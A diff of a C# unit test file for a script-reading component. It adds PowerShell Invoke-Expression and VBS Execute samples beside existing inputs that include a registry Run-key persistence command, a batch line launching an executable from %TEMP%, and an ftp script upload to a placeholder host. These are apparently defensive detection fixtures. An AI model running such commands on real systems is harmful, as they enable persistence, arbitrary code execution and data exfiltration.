@@ -150,6 +150,8 @@ public sealed class ScriptTextTests
     [InlineData("a.bat", "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v a /d garden")]
     [InlineData("a.bat", "%TEMP%\\garden.exe")]
     [InlineData("a.bat", "ftp -s:C:\\commands.txt upload.garden.example")]
+    [InlineData("a.ps1", "$f = Get-Content garden.txt\r\nInvoke-Expression $f")]
+    [InlineData("a.vbs", "Execute garden")]
     [InlineData("a.py", "import os\nos.system('calc')\n")]
     [InlineData("a.php", "<?php echo 1; ?>")]
     [InlineData("a.aspx", "<html><script runat=server>void Page_Load() { }</script></html>")]
@@ -226,7 +228,7 @@ public sealed class ScriptTextTests
 
         Assert.InRange(ScriptText.Read(script, isBatch: true, isPowerShell: false).Text.Length, 0, script.Length + 5_000_000);
         ScriptText.Read(script, isBatch: false, isPowerShell: true);
-        Assert.True(ScriptCommands.Read(script, hasPlainPaths: true, comment: "#").Listing.Length < 20_000);
+        Assert.True(ScriptCommands.Read(script, ScriptLanguage.PowerShell).Listing.Length < 20_000);
 
         Assert.True(clock.Elapsed < TimeSpan.FromSeconds(5), $"took {clock.Elapsed}");
     }
